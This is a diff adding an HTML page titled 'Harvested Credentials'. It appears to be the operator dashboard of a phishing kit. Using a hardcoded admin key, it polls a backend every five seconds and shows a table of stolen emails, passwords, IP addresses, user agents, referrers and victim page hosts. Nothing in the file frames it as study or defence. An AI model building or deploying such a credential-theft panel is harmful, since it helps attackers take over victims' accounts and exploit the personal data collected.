@@ -1,0 +1,48 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="UTF-8">
+  <title>Harvested Credentials</title>
+  <style>
+    body { font-family: monospace; background:#111; color:#eee; padding:20px; }
+    h1 { color:#4f4; }
+    table { border-collapse: collapse; width:100%; }
+    th, td { border:1px solid #333; padding:8px; text-align:left; word-break:break-all; }
+    th { background:#222; }
+    tr:nth-child(even) { background:#1a1a1a; }
+    #count { color:#4f4; margin-bottom:16px; }
+  </style>
+</head>
+<body>
+  <h1>Harvested Credentials</h1>
+  <div id="count"></div>
+  <table id="table">
+    <thead>
+      <tr><th>ID</th><th>Email</th><th>Password</th><th>IP</th><th>User Agent</th><th>Referrer</th><th>Host</th><th>Time</th></tr>
+    </thead>
+    <tbody></tbody>
+  </table>
+  <script>
+    const KEY = 'change-me-admin-secret';   // MUST match ADMIN_SECRET
+    async function load() {
+      try {
+        const r = await fetch('/admin?key=' + encodeURIComponent(KEY));
+        const j = await r.json();
+        document.getElementById('count').textContent = j.count + ' record(s)';
+        const tbody = document.querySelector('#table tbody');
+        tbody.innerHTML = '';
+        (j.data || []).forEach(row => {
+          const tr = document.createElement('tr');
+          tr.innerHTML =
+            `<td>${row.id}</td><td>${row.email||''}</td><td>${row.password||''}</td>` +
+            `<td>${row.ip||''}</td><td>${row.user_agent||''}</td><td>${row.referrer||''}</td>` +
+            `<td>${row.page_host||''}</td><td>${row.created_at||''}</td>`;
+          tbody.appendChild(tr);
+        });
+      } catch (e) { document.getElementById('count').textContent = 'Error: ' + e; }
+    }
+    load();
+    setInterval(load, 5000);
+  </script>
+</body>
+</html>
